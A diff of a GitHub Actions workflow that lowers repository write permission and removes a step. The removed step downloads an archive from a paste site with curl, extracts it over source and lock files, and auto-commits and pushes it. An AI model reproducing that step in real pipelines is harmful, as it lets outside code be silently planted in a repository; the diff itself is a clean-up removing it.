@@ -6,7 +6,7 @@ on:
   workflow_dispatch:
 
 permissions:
-  contents: write
+  contents: read
   pages: write
   id-token: write
 
@@ -19,21 +19,6 @@ jobs:
     runs-on: ubuntu-latest
     steps:
       - uses: actions/checkout@v4
-      - name: Restore large source files
-        shell: bash
-        run: |
-          set -euo pipefail
-          SHA=8d361b790beec3df6d1cc02553d692b12690e0e49180e6c14869c8f7d26ffab2
-          if [ -s package-lock.json ] && [ -s src/game/engine/models.ts ] && [ -s src/game/engine/world.ts ] && [ -s src/game/engine/GameEngine.ts ] && [ "$(stat -c%s src/styles.css 2>/dev/null || echo 0)" -gt 1000 ]; then
-            exit 0
-          fi
-          curl -fsSL --retry 5 --retry-delay 5 -o /tmp/src.tar.xz https://paste.c-net.org/NitroReaches
-          echo "$SHA  /tmp/src.tar.xz" | sha256sum -c -
-          tar -xJf /tmp/src.tar.xz
-          git config user.name github-actions[bot]
-          git config user.email 41898282+github-actions[bot]@users.noreply.github.com
-          git add package-lock.json src/game/engine/models.ts src/game/engine/world.ts src/game/engine/GameEngine.ts src/styles.css
-          git diff --cached --quiet || (git commit -m "Restore package lock and large source files [skip ci]" && git push)
       - uses: actions/setup-node@v4
         with:
           node-version: 20
